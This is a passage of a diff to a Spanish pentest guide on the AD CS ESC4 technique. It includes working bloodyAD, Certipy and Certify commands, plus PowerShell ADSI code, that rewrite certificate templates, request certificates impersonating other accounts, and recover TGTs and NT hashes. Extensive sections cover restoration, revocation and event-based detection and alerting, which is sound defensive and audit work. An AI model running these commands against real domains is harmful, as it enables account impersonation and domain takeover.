+Es comodísimo, pero mientras la plantilla esté así **cualquier cuenta del dominio puede hacer lo mismo que nosotros**, y además deja de servir a sus usuarios legítimos, que se quedan sin sus EKU y sin sus permisos de inscripción hasta que la restauremos. Desde la versión 5.1.0 se puede acotar un poco, porque la opción admite un SID (`-write-default-configuration [SID_USUARIO]`) que recibe el control en lugar de `Authenticated Users`, a los que solo deja la lectura (con un aviso de la propia herramienta: si el SID es de una cuenta que no controlamos, perdemos la posibilidad de restaurar). Y hay un caso en el que directamente falla, porque todos los cambios viajan en una única escritura que incluye la DACL: con un permiso que solo alcanza a los atributos, el DC la rechaza entera y hay que ir por el camino manual.
 
 {{< nota >}}
 **NOTA**: Certipy guarda la copia en `[PLANTILLA].json` cada vez que escribe. En una segunda ejecución el fichero ya existe y Certipy pregunta si lo sobrescribe, y responder `y` sustituye la copia buena por la configuración ya modificada. Conviene duplicar el fichero en cuanto se crea, o haber hecho antes la copia con `-save-configuration` y otro nombre.
@@ -313,7 +303,9 @@ La primera es que, mientras la plantilla esté así, **cualquier cuenta del domi
 
 ### Modificación atributo por atributo
 
-El camino manual cambia **solo lo que le falta a la plantilla**, y es el adecuado cuando el permiso es parcial o cuando no queremos dejarla inservible ni abierta a todo el dominio. Cada condición pendiente es una escritura con `bloodyAD set object`, que recibe el nombre distinguido del objeto, el atributo y el valor nuevo en `-v` (el valor sustituye al que hubiera, y la opción se repite cuando el atributo admite varios).
+El camino manual toca **solo los atributos que le faltan a la plantilla**, y es el adecuado cuando el permiso es parcial o cuando no queremos dejarla inservible ni abierta a todo el dominio. Cada condición pendiente es una escritura con `bloodyAD set object`, que recibe el nombre distinguido del objeto, el atributo y el valor nuevo en `-v` (el valor sustituye al que hubiera, y la opción se repite cuando el atributo admite varios).
+
+![La misma plantilla antes y después de la modificación, con el atributo que cambia en cada campo](esc4-plantilla.svg)
 
 Para que el solicitante pueda indicar el titular escribimos `1` en `msPKI-Certificate-Name-Flag`, lo que deja `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` como único indicador activo.
 
@@ -328,14 +320,14 @@ bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] set object '[D
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] set object '[DN_PLANTILLA]' msPKI-RA-Signature -v 0
 ```
 
-Cuando le falta un EKU de autenticación, el OID de `Client Authentication` se escribe en los dos atributos que guardan los usos del certificado (en las plantillas de la versión 2 o posterior el que decide es `msPKI-Certificate-Application-Policy`, y escribir también el otro los deja coherentes).
+Cuando le falta un EKU de autenticación, el OID de `Client Authentication` se escribe en los dos atributos que guardan los usos del certificado (en las plantillas de la versión 2 o posterior la CA aplica `msPKI-Certificate-Application-Policy` y en las de la versión 1, `pKIExtendedKeyUsage`, así que con los dos se cubren ambos casos).
 
 ```bash
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] set object '[DN_PLANTILLA]' pKIExtendedKeyUsage -v 1.3.6.1.5.5.7.3.2
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] set object '[DN_PLANTILLA]' msPKI-Certificate-Application-Policy -v 1.3.6.1.5.5.7.3.2
 ```
 
-Queda el permiso de inscripción, que vive en la DACL y por tanto exige poder modificarla (con la propiedad del objeto, el control total o `Write Dacl`). `add genericAll` concede el control total sobre el objeto a la cuenta que indiquemos, por su nombre o por su SID, y ese control incluye la inscripción.
+Queda el permiso de inscripción, que vive en la DACL y por tanto exige poder modificarla (con la propiedad del objeto, el control total o `Write Dacl`). `add genericAll` concede el control total sobre el objeto a la cuenta que indiquemos, por su nombre o por su SID, y ese control incluye la inscripción (es más de lo que hace falta, y por eso es lo primero que se retira al terminar).
 
 ```bash
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] add genericAll '[DN_PLANTILLA]' [USUARIO]
@@ -343,27 +335,19 @@ bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] add genericAll
 
 La cuenta que recibe el permiso puede ser distinta de la que escribe, y eso resulta útil cuando una cuenta controla la plantilla y es otra la que va a pedir el certificado.
 
-Los cambios de atributos se pueden hacer también con `modifyCertTemplate`, que tiene dos ventajas para este trabajo: `-add` añade un indicador o un EKU sin tocar los que ya había, y antes de escribir muestra el valor anterior, que es el que después hará falta para restaurar con `-value`.
-
-```bash
-python3 modifyCertTemplate.py -template [PLANTILLA] -add enrollee_supplies_subject -property msPKI-Certificate-Name-Flag -dc-ip [IP_DC] [DOMINIO]/[USUARIO]:[PASSWORD]
-python3 modifyCertTemplate.py -template [PLANTILLA] -add "client authentication" -property pKIExtendedKeyUsage -dc-ip [IP_DC] [DOMINIO]/[USUARIO]:[PASSWORD]
-python3 modifyCertTemplate.py -template [PLANTILLA] -property msPKI-Certificate-Name-Flag -value [VALOR_ORIGINAL] -dc-ip [IP_DC] [DOMINIO]/[USUARIO]:[PASSWORD]
-```
-
 ### Permisos sobre el propietario y la DACL
 
-Cuando lo que tenemos es `Write Owner` o `Write Dacl` sin escritura sobre los atributos, antes de lo anterior hay que recorrer el camino de la tabla del Background, que acaba siempre en concedernos el control total. Con `Write Owner` empezamos por hacernos propietarios de la plantilla, sabiendo que **ese cambio no lo vamos a poder deshacer**: Active Directory solo deja que una cuenta sin privilegios [se ponga a sí misma como propietaria](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/e42f988c-72a0-4f8d-a705-7235eac175d9), de modo que devolver la propiedad a quien la tenía queda en manos de un administrador (o de la cuenta de administrador que vamos a suplantar, si el alcance de la auditoría admite usarla para eso). Hay que anotar el propietario original para comunicarlo, y reservar este camino para cuando sea el único que tenemos (con `Write Dacl` disponible, el propietario se deja como está).
+Cuando lo que tenemos es `Write Dacl` sin escritura sobre los atributos, basta con el `add genericAll` de antes para darnos el control total y seguir por cualquiera de los dos caminos. Con `Write Owner` hay un paso previo, hacernos propietarios de la plantilla, y ese paso tiene una pega seria: **no lo vamos a poder deshacer**. Active Directory solo deja que una cuenta sin privilegios [se ponga a sí misma como propietaria](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/e42f988c-72a0-4f8d-a705-7235eac175d9), así que devolverle la plantilla a su dueño original es cosa de un administrador del bosque (o de la cuenta que vamos a suplantar, si tiene ese nivel y el alcance de la auditoría admite usarla para eso). Por eso este camino se reserva para cuando no hay otro, y antes de tomarlo se anota quién era el propietario para poder comunicarlo.
 
 ```bash
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] set owner '[DN_PLANTILLA]' [USUARIO]
 ```
 
-Como propietarios, o con `Write Dacl` desde el principio, el `add genericAll` del apartado anterior nos da el control total, y con él ya se puede modificar la plantilla por cualquiera de los dos caminos.
+Ya como propietarios, el mismo `add genericAll` nos da el control total.
 
 ### Solicitud del certificado
 
-Con la plantilla en las condiciones de ESC1, el certificado se pide con `certipy-ad req`, indicando la CA en `-ca`, la plantilla en `-template` y el servidor de la CA en `-target`, más las dos opciones que hacen el trabajo: **`-upn`**, con el nombre de la cuenta que queremos suplantar, y **`-sid`**, con su SID.
+Con la plantilla ya modificada, el certificado se pide con `certipy-ad req`, indicando la CA en `-ca`, la plantilla en `-template` y el servidor de la CA en `-target`, más las dos opciones que hacen el trabajo: **`-upn`**, con el nombre de la cuenta que queremos suplantar, y **`-sid`**, con su SID.
 
 ```bash
 certipy-ad req -u [USUARIO]@[DOMINIO] -p [PASSWORD] -dc-ip [IP_DC] -target [FQDN_CA] -ca [NOMBRE_CA] -template [PLANTILLA] -upn [CUENTA_OBJETIVO]@[DOMINIO] -sid [SID_OBJETIVO]
@@ -375,7 +359,7 @@ Con un ticket de Kerberos, `-k` sustituye a `-u` y `-p`, y `-target-ip` fija la 
 KRB5CCNAME=[USUARIO].ccache certipy-ad req -k -target [FQDN_CA] -target-ip [IP_CA] -dc-host [FQDN_DC] -dc-ip [IP_DC] -ca [NOMBRE_CA] -template [PLANTILLA] -upn [CUENTA_OBJETIVO]@[DOMINIO] -sid [SID_OBJETIVO]
 ```
 
-El SID hace falta por la actualización [KB5014754](https://support.microsoft.com/en-us/topic/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers-ad2c23b0-15d8-4340-a468-4d4f3b188f16) de mayo de 2022, desde la que los certificados de las plantillas que construyen el titular a partir del directorio llevan la extensión `1.3.6.1.4.1.311.25.2` con el SID de la cuenta. El controlador de dominio rechaza la autenticación cuando ese SID es distinto del de la cuenta que se autentica, y también cuando el certificado carece de él y de cualquier otra correspondencia fuerte con la cuenta (un comportamiento que desde febrero de 2025 se aplica por defecto). En una plantilla en la que el titular lo pone el solicitante, ese dato también tiene que ponerlo él, y Certipy incluye en la solicitud el SID indicado en `-sid`, tanto en esa extensión como en una URL del nombre alternativo. El SID de la cuenta objetivo es el del dominio seguido de su RID (`500` para el administrador integrado), y se consulta con `bloodyAD`.
+El SID hace falta desde la actualización [KB5014754](https://support.microsoft.com/en-us/topic/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers-ad2c23b0-15d8-4340-a468-4d4f3b188f16) (mayo de 2022). Con ella, los certificados de las plantillas que sacan el titular del directorio llevan una extensión (`1.3.6.1.4.1.311.25.2`) con el SID de la cuenta, y el controlador de dominio la comprueba al autenticar: rechaza el certificado si el SID es de otra cuenta, y también si falta y no hay ninguna otra correspondencia fuerte entre el certificado y la cuenta (desde febrero de 2025 es el comportamiento por defecto, y desde septiembre de ese año ya no se puede desactivar). En nuestra plantilla el titular lo pone quien pide el certificado, así que el SID también nos toca ponerlo a nosotros, y eso es lo que hace Certipy con `-sid`, que lo incluye en la solicitud tanto en esa extensión como en una URL del nombre alternativo. El SID de la cuenta objetivo es el del dominio seguido de su RID (`500` para el administrador integrado), y se consulta con `bloodyAD`.
 
 ```bash
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get object [CUENTA_OBJETIVO] --attr objectSid
@@ -383,7 +367,7 @@ bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get object [CU
 
 Cuando el objetivo es una cuenta de equipo (la de un controlador de dominio, por ejemplo), `-dns [FQDN_EQUIPO]` ocupa el lugar de `-upn`. Si todo encaja, la CA emite el certificado en el momento y Certipy lo guarda con su clave privada en `[CUENTA_OBJETIVO].pfx`, después de mostrar dos líneas que confirman que la CA ha aceptado la identidad indicada (`Got certificate with UPN` y `Certificate object SID is`). Conviene anotar también el `Request ID` de esa salida, que es el dato con el que al terminar se pide la revocación del certificado.
 
-Si la CA rechaza la solicitud justo después de la modificación, lo primero es esperar unos minutos y repetirla, porque la CA puede tardar en recoger el cambio de la plantilla. Las otras causas habituales son las de cualquier solicitud con Certipy: una dirección de la CA inalcanzable (que se arregla con `-target-ip`) y un tamaño de clave inferior al que fija la plantilla en `Minimum RSA Key Length` (que se indica con `-key-size`).
+Si la CA rechaza la solicitud justo después de la modificación, lo primero es esperar unos minutos y repetirla, porque la CA puede tardar en recoger el cambio (y si hay varios controladores de dominio, antes tiene que replicarse desde el que hemos usado para escribir). Las otras causas habituales son las de cualquier solicitud con Certipy: una dirección de la CA inalcanzable (que se arregla con `-target-ip`) y un tamaño de clave inferior al que fija la plantilla en `Minimum RSA Key Length` (que se indica con `-key-size`).
 
 ### Obtención del TGT
 
@@ -393,12 +377,10 @@ Con el certificado, `certipy-ad auth` se autentica ante el KDC mediante PKINIT.
 certipy-ad auth -pfx [CUENTA_OBJETIVO].pfx -dc-ip [IP_DC]
 ```
 
-Certipy muestra las identidades que contiene el certificado (el UPN y el SID, este último por sus dos vías), obtiene **el TGT de la cuenta suplantada** y lo guarda en `[CUENTA_OBJETIVO].ccache`. Recupera además el hash NT de esa cuenta, que aquí sí tiene valor, porque es una credencial de la víctima que sigue sirviendo mientras no cambie su contraseña (allí donde NTLM esté permitido). A partir de este punto trabajamos con el ticket, que se carga en `KRB5CCNAME` para que cada herramienta lo use con su opción de Kerberos, por ejemplo para abrir una sesión de WinRM o para replicar las credenciales del dominio cuando la cuenta suplantada puede hacerlo.
+Certipy muestra las identidades que contiene el certificado (el UPN y el SID, este último por sus dos vías), obtiene **el TGT de la cuenta suplantada** y lo guarda en `[CUENTA_OBJETIVO].ccache`. Recupera además el hash NT de esa cuenta, que en esta técnica sí tiene valor, porque es una credencial de la víctima que sigue sirviendo mientras no cambie su contraseña (allí donde NTLM esté permitido). A partir de este punto trabajamos con el ticket, que se carga en `KRB5CCNAME` y se usa como cualquier otro (los comandos para abrir una sesión de WinRM o para replicar las credenciales del dominio están en el apartado "Uso del ticket" de [ADCS ESC13](https://ciberguenzas.github.io/posts/adcs-esc13/)).
 
 ```bash
 export KRB5CCNAME=[CUENTA_OBJETIVO].ccache
-evil-winrm -i [FQDN_SERVIDOR] -r [REALM] -K [CUENTA_OBJETIVO].ccache
-impacket-secretsdump -just-dc-user '[CUENTA]' '[DOMINIO]/[CUENTA_OBJETIVO]@[FQDN_DC]' -dc-ip [IP_DC] -target-ip [IP_DC] -k -no-pass
 ```
 
 ### Restauración de la plantilla
@@ -420,7 +402,7 @@ Un `certipy-ad find` como el de la valoración confirma que la plantilla ha qued
 
 ## Explotación desde Windows
 
-En un equipo Windows con una sesión del dominio el recorrido es el mismo, con **Certify** para modificar la plantilla y pedir el certificado y **Rubeus** para iniciar sesión con él.
+En un equipo Windows con una sesión del dominio el recorrido es el mismo, con **Certify** para modificar la plantilla y pedir el certificado y **Rubeus** para iniciar sesión con él. Hace falta **Certify 2**, que hay que compilar porque no se distribuye en binario: los `Certify.exe` ya compilados que circulan suelen ser de la versión 1, que no tiene ni `manage-template` ni las opciones `--upn` y `--sid`.
 
 ### Modificación de la plantilla
 
@@ -441,22 +423,45 @@ Certify.exe manage-template --template [PLANTILLA] --owner [SID_USUARIO]
 Certify.exe manage-template --template [PLANTILLA] --write-property [SID_USUARIO]
 ```
 
-Otra opción es StandIn, que selecciona la plantilla con `--filter` (el nombre tiene que ser exacto) y separa cada cambio en `--add` y `--remove`, lo que hace más fácil deshacerlo después.
+Sin Certify 2, los mismos cambios se pueden hacer con PowerShell y ADSI, sin llevar ninguna herramienta al equipo. Este bloque invierte el indicador `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` de la plantilla (y lanzado una segunda vez lo deja como estaba).
 
 ```powershell
-StandIn.exe --adcs --filter [PLANTILLA] --ess --add
-StandIn.exe --adcs --filter [PLANTILLA] --pend --remove
-StandIn.exe --adcs --filter [PLANTILLA] --clientauth --add
-StandIn.exe --adcs --filter [PLANTILLA] --ntaccount "[DOMINIO]\[USUARIO]" --enroll --add
+$templateName = "[PLANTILLA]"
+$rootDSE = New-Object DirectoryServices.DirectoryEntry("LDAP://RootDSE")
+$ldapPath = "LDAP://CN=Certificate Templates,CN=Public Key Services,CN=Services,$($rootDSE.configurationNamingContext)"
+$ldap = New-Object DirectoryServices.DirectoryEntry($ldapPath)
+$searcher = New-Object DirectoryServices.DirectorySearcher
+$searcher.SearchRoot = $ldap
+$searcher.Filter = "(&(objectClass=pKICertificateTemplate)(cn=$templateName))"
+$template = $searcher.FindOne().GetDirectoryEntry()
+$curValue = $template.Properties["msPKI-Certificate-Name-Flag"].Value
+$template.Properties["msPKI-Certificate-Name-Flag"].Value = $curValue -bxor 0x00000001
+$template.CommitChanges()
+$ldap.Close()
 ```
 
-Y sin ninguna de las dos, los mismos cambios se hacen con PowerView, donde `Set-DomainObject` escribe los atributos (`-XOR` invierte un indicador y `-Set` fija un valor) y `Add-DomainObjectAcl` añade la entrada de inscripción con el GUID del derecho `Enroll`.
+Y este otro añade a la DACL una entrada con el derecho de inscripción (identificado por su GUID) para la cuenta que indiquemos, que es el permiso mínimo que hace falta para pedir el certificado.
 
 ```powershell
-Set-DomainObject -SearchBase "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,[DN_BOSQUE]" -Identity [PLANTILLA] -XOR @{'mspki-certificate-name-flag'=1} -Verbose
-Set-DomainObject -SearchBase "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,[DN_BOSQUE]" -Identity [PLANTILLA] -XOR @{'mspki-enrollment-flag'=2} -Verbose
-Set-DomainObject -SearchBase "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,[DN_BOSQUE]" -Identity [PLANTILLA] -Set @{'mspki-ra-signature'=0} -Verbose
-Add-DomainObjectAcl -TargetIdentity [PLANTILLA] -PrincipalIdentity [USUARIO] -RightsGUID "0e10c968-78fb-11d2-90d4-00c04f79dc55" -TargetSearchBase "LDAP://CN=Configuration,[DN_BOSQUE]" -Verbose
+$templateName = "[PLANTILLA]"
+$principalName = "[USUARIO]"
+$rootDSE = New-Object DirectoryServices.DirectoryEntry("LDAP://RootDSE")
+$template = [ADSI]"LDAP://CN=$templateName,CN=Certificate Templates,CN=Public Key Services,CN=Services,$($rootDSE.configurationNamingContext)"
+$objectTypeByteArray = [GUID]"0e10c968-78fb-11d2-90d4-00c04f79dc55"
+$inheritedObjectTypeByteArray = [GUID]"00000000-0000-0000-0000-000000000000"
+$account = New-Object System.Security.Principal.NTAccount($principalName)
+$sid = $account.Translate([System.Security.Principal.SecurityIdentifier])
+$ace = New-Object DirectoryServices.ActiveDirectoryAccessRule(
+    $sid,
+    [System.DirectoryServices.ActiveDirectoryRights]::ExtendedRight,
+    [System.Security.AccessControl.AccessControlType]::Allow,
+    $objectTypeByteArray,
+    [System.Security.AccessControl.InheritanceFlags]::None,
+    $inheritedObjectTypeByteArray
+)
+$acl = $template.psbase.ObjectSecurity
+$acl.AddAccessRule($ace)
+$template.psbase.CommitChanges()
 ```
 
 ### Solicitud del certificado
@@ -481,13 +486,15 @@ Con el ticket cargado, el acceso se comprueba contra un equipo remoto (el token 
 
 ## Duración y alcance del acceso
 
-Lo que obtenemos con ESC4 es **una credencial de otra cuenta**, y por eso el acceso es el de esa cuenta completa, con sus grupos, sus privilegios y sus permisos sobre cualquier recurso. El TGT dura lo que marque la política de Kerberos del dominio (10 horas con la [configuración por defecto](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/security-policy-settings/maximum-lifetime-for-user-ticket)), pero se puede volver a pedir mientras el certificado sea válido, y esa validez es la que tenía la plantilla en `Validity Period` en el momento de la emisión (un año si la sobrescribimos con Certipy, lo que tuviera configurado si la modificamos a mano).
+Lo que obtenemos con ESC4 es **una credencial de otra cuenta**, y por eso el acceso es el de esa cuenta completa, con todos sus grupos y privilegios. El TGT dura lo que marque la política de Kerberos del dominio (10 horas con la [configuración por defecto](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/security-policy-settings/maximum-lifetime-for-user-ticket)), pero se puede volver a pedir mientras el certificado sea válido, y esa validez es la que tenía la plantilla en `Validity Period` en el momento de la emisión (un año si la sobrescribimos con Certipy, lo que tuviera configurado si la modificamos a mano).
 
-El certificado funciona aquí como una clave pública añadida al `authorized_keys` de un servidor SSH, que sigue abriendo la puerta aunque el usuario cambie su contraseña y que solo deja de servir cuando alguien la borra del fichero. Con el certificado ocurre lo mismo: **ni un cambio de contraseña de la víctima ni la restauración de la plantilla lo invalidan**, y solo deja de servir cuando caduca o cuando la CA lo revoca. Para quien audita, eso significa que restaurar la plantilla deja abierto el acceso que ya se ha obtenido, así que el certificado hay que custodiarlo como la credencial que es y pedir su revocación al terminar. Para quien defiende, encontrar una plantilla modificada y arreglarla tampoco basta, porque quedan por localizar y revocar los certificados que se emitieron mientras estuvo así.
+El certificado funciona aquí como una clave pública añadida al `authorized_keys` de un servidor SSH, que sigue abriendo la puerta aunque el usuario cambie su contraseña y que solo deja de servir cuando alguien la borra del fichero. Con el certificado ocurre lo mismo: **ni un cambio de contraseña de la víctima ni la restauración de la plantilla lo invalidan**, y solo deja de servir cuando caduca o cuando la CA lo revoca. En una auditoría eso significa que restaurar la plantilla deja el acceso tal cual, así que el `.pfx` se guarda como la credencial que es y al terminar se pide la revocación del certificado y el cambio de contraseña de la cuenta suplantada (el hash NT que recuperó Certipy sigue valiendo hasta entonces). Y quien se encuentre una plantilla modificada desde el lado de la defensa tiene el mismo problema: con arreglarla se queda corto, porque faltan por localizar y revocar los certificados que se emitieron mientras estuvo así.
 
 ## Detección
 
 Desde el lado de la defensa, ESC4 deja rastro en tres momentos: **el cambio en la plantilla**, que queda en el DC en el que se escribe (y más tarde en la CA), **la emisión del certificado**, que queda en la CA, y **la autenticación**, que queda en el DC que entrega el TGT. El primero es el propio de esta técnica, y también el único que permite detectarla antes de que el certificado exista.
+
+![Eventos que deja ESC4 en el DC y en la CA en cada momento: el cambio en la plantilla, la solicitud del certificado y la autenticación](esc4-deteccion.svg)
 
 | Dónde | Qué registro | Qué dato deja | Qué hace falta para tenerlo |
 |---|---|---|---|
@@ -500,15 +507,17 @@ Desde el lado de la defensa, ESC4 deja rastro en tres momentos: **el cambio en l
 
 ### Cambios en la plantilla
 
-El cambio se escribe por LDAP en un controlador de dominio, y ese DC lo recoge en el evento [`5136`](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-5136) ("A directory service object was modified"), que indica la cuenta que escribe, el objeto, su clase (`pKICertificateTemplate`), el atributo y el valor. El evento solo se genera si la plantilla tiene una **entrada de auditoría de escritura en su SACL**, algo que hay que configurar expresamente en los objetos del contenedor de plantillas. Con ella, el DC registra también el evento [`4662`](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4662) ("An operation was performed on an object"), con la cuenta y el tipo de acceso, que diferencia la escritura de atributos de la modificación de la DACL (`WRITE_DAC`) y del cambio de propietario (`WRITE_OWNER`).
+El cambio se escribe por LDAP en un controlador de dominio, y ese DC lo recoge en el evento [`5136`](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-5136) ("A directory service object was modified"), que indica la cuenta que escribe, el objeto, su clase (`pKICertificateTemplate`), el atributo y el valor. El evento solo se genera si la plantilla tiene una **entrada de auditoría de escritura en su SACL**, algo que hay que configurar expresamente en los objetos del contenedor de plantillas, y sale en el DC en el que se hace la escritura. Como la partición de configuración se puede escribir en cualquier controlador del bosque, la auditoría tiene que estar activa en todos. Con ella, el DC registra también el evento [`4662`](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4662) ("An operation was performed on an object"), con la cuenta y el tipo de acceso, que diferencia la escritura de atributos de la modificación de la DACL (`WRITE_DAC`) y del cambio de propietario (`WRITE_OWNER`). En este evento el atributo aparece por su GUID del esquema, que es `ea1dddc4-60ff-416e-8cc0-17cee534bce7` para `msPKI-Certificate-Name-Flag` y `d15ef7d8-f226-46db-ae79-b34e560bd12c` para `msPKI-Enrollment-Flag`.
 
 Los atributos que interesan en el `5136` son los de la tabla del Background, y de todos ellos el más significativo es **`msPKI-Certificate-Name-Flag`** cuando pasa a tener activo el bit `0x1`, seguido de `nTSecurityDescriptor`, `msPKI-Enrollment-Flag`, `msPKI-RA-Signature`, `pKIExtendedKeyUsage` y `msPKI-Certificate-Application-Policy`. Una sobrescritura con Certipy deja además una huella reconocible, porque escribe todos esos atributos a la vez y desde la misma cuenta.
 
-La CA deja su propio rastro de los cambios con los eventos `4899` ("A Certificate Services template was updated") y `4900` ("Certificate Services template security was updated"), que guardan el contenido o los permisos anteriores junto con los nuevos. Además de la auditoría habitual de la CA, [necesitan un indicador propio](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/dn786432%28v=ws.11%29), `EDITF_AUDITCERTTEMPLATELOAD`, que se activa con `certutil -setreg policy\EditFlags +EDITF_AUDITCERTTEMPLATELOAD`. Tienen una limitación importante, y es que **la CA los genera al recibir la siguiente solicitud de esa plantilla**, que es el momento en que compara la copia que tiene en memoria con la del directorio, y hasta entonces el cambio pasa inadvertido para ella. Sirven por tanto para reconstruir lo ocurrido y para alertar en el momento del abuso (la solicitud del atacante puede ser la que los dispare), pero quedan en nada si el servidor de la CA se reinicia entre el cambio y la solicitud. Tampoco recogen qué cuenta hizo el cambio (ese dato solo lo dan el `5136` y el `4662`), así que en la práctica el `4899` se correlaciona con el `4887` que llega a continuación, donde sí figura quién pide el certificado. Sobre el contenido del `4899` (y del `4898`, que la CA registra al cargar una plantilla) hay [reglas públicas](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_adcs_certificate_template_configuration_vulnerability.yml) que alertan cuando el contenido nuevo de la plantilla incluye `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`, sola o acompañada de un EKU de autenticación.
+La CA deja su propio rastro con los eventos `4899` ("A Certificate Services template was updated") y `4900` ("Certificate Services template security was updated"), que guardan el contenido o los permisos anteriores junto con los nuevos. Además de la auditoría habitual de la CA, [necesitan un indicador propio](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/dn786432%28v=ws.11%29), `EDITF_AUDITCERTTEMPLATELOAD`, que se activa con `certutil -setreg policy\EditFlags +EDITF_AUDITCERTTEMPLATELOAD`.
+
+La pega de estos dos eventos es que **la CA los genera al recibir la siguiente solicitud de esa plantilla** (es cuando compara la copia que tiene en memoria con la del directorio), así que mientras nadie pida un certificado el cambio pasa inadvertido para ella, y si el servidor se reinicia entre el cambio y la solicitud ni siquiera llegan a generarse. Tampoco dicen qué cuenta hizo el cambio, que es un dato que solo dan el `5136` y el `4662`. En la práctica el `4899` se usa junto con el `4887` que llega justo después, donde sí figura quién pide el certificado (que puede ser una cuenta distinta de la que hizo el cambio), y con eso se caza el caso habitual, porque lo normal es que sea la propia solicitud del atacante la que dispare el evento. Sobre el contenido del `4899` (y del `4898`, que la CA registra al cargar una plantilla) hay [reglas públicas](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_adcs_certificate_template_configuration_vulnerability.yml) que alertan cuando el contenido nuevo de la plantilla incluye `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`, sola o acompañada de un EKU de autenticación.
 
 ### Emisión del certificado
 
-El segundo rastro queda en la CA, que registra la solicitud en el evento `4886` y la emisión en el `4887`, los dos con la cuenta que hace la petición (`Requester`) y con sus atributos (`Attributes`). Ninguno de los dos recoge las extensiones del certificado, así que el titular alternativo queda fuera de ellos como norma general, pero Certipy envía además el nombre indicado en `-upn` como atributo de la solicitud. En ese caso `Attributes` contiene `CertificateTemplate:[PLANTILLA]` junto con `SAN:upn=[CUENTA_OBJETIVO]@[DOMINIO]` (seguido, cuando se usa `-sid`, de una URL con el SID), que es el patrón que buscan [las reglas de detección públicas de ESC1](https://research.splunk.com/endpoint/cbe761fc-d945-4c8c-a71d-e26d12255d32/). Compararlo con la cuenta de `Requester` es lo que confirma que el certificado se ha pedido a nombre de otra.
+El segundo rastro queda en la CA, que registra la solicitud en el evento `4886` y la emisión en el `4887`, los dos con la cuenta que hace la petición (`Requester`) y con sus atributos (`Attributes`). Ninguno de los dos recoge las extensiones del certificado, así que el titular alternativo queda fuera de ellos como norma general, pero Certipy envía además el nombre indicado en `-upn` como atributo de la solicitud. En ese caso `Attributes` contiene `CertificateTemplate:[PLANTILLA]` junto con `SAN:upn=[CUENTA_OBJETIVO]@[DOMINIO]` (seguido, cuando se usa `-sid`, de una URL con el SID), que es el patrón que buscan [las reglas de detección públicas](https://research.splunk.com/endpoint/cbe761fc-d945-4c8c-a71d-e26d12255d32/) para este tipo de solicitud. Compararlo con la cuenta de `Requester` es lo que confirma que el certificado se ha pedido a nombre de otra.
 
 La referencia completa es la **base de datos de la CA**, que guarda cada solicitud tal como llegó. `certutil -view` permite consultarla, y con `-v` y la columna `RawRequest` muestra la solicitud ya interpretada, incluido el nombre alternativo que pidió el solicitante, junto a la cuenta que la envió.
 
@@ -526,15 +535,18 @@ Los intentos fallidos también dejan señal, porque cuando el certificado llega 
 
 ### Criterios de alerta
 
-ESC4 tiene una señal que casi no admite usos legítimos, porque **las plantillas de un dominio cambian muy pocas veces** y cuando lo hacen es dentro de una tarea planificada de quien administra la PKI. La primera alerta se define por tanto sobre cualquier `5136` cuyo objeto sea una plantilla, con prioridad máxima cuando el atributo es `msPKI-Certificate-Name-Flag` o `nTSecurityDescriptor` y la cuenta que escribe no pertenece al equipo de la PKI. La segunda, sobre los `4899` y `4900`, que confirman el cambio desde la CA aunque lleguen más tarde. La tercera es la de las solicitudes en las que el nombre pedido es distinto del de la cuenta que lo pide (en `Attributes` del `4887` o en la base de datos), y la cuarta, la de los `4768` con certificado para cuentas privilegiadas que nunca se autentican así.
+ESC4 tiene una señal con muy pocos usos legítimos, porque **las plantillas de un dominio cambian muy pocas veces** y cuando lo hacen es dentro de una tarea planificada de quien administra la PKI, y eso permite alertas con muy poco ruido.
+
+| Alerta | Dónde se ve | Cuándo salta |
+|---|---|---|
+| Escritura en una plantilla | Evento `5136` con `ObjectClass` igual a `pKICertificateTemplate` | Siempre, y con prioridad máxima si el atributo es `msPKI-Certificate-Name-Flag` o `nTSecurityDescriptor` o si la cuenta que escribe es ajena al equipo de la PKI |
+| Plantilla que llega cambiada a la CA | Eventos `4899` y `4900` | Siempre, y más si el contenido nuevo incluye `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` |
+| Certificado pedido a nombre de otra cuenta | Campo `Attributes` del `4887` o base de datos de la CA | El nombre pedido es distinto del de la cuenta que hace la solicitud |
+| Autenticación con certificado de una cuenta privilegiada | Evento `4768` | La cuenta nunca se autentica así, o el número de serie lleva a un certificado que pidió otra |
+
